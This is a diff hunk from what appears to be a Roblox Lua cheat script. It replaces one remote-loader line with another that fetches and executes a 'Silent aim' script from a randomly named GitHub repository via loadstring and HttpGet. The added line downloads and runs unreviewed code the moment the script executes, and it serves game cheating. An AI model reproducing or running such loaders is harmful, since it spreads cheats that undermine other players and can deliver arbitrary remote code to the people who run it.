@@ -4346,4 +4346,4 @@ end)
 Library:Notify("Thank you for using this script!", 6, "Ro-Netrium", "flame")
 
 task.wait(1)
-loadstring(game:HttpGet("https://raw.githubusercontent.com/TheRealAvrwm/Zephyr-V2/refs/heads/main/script.lua", true))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/NXC9UVXK/fJoKiecq-LOCALRNET/refs/heads/main/7gTbA5Yy-Silent%20aim.lua"))()
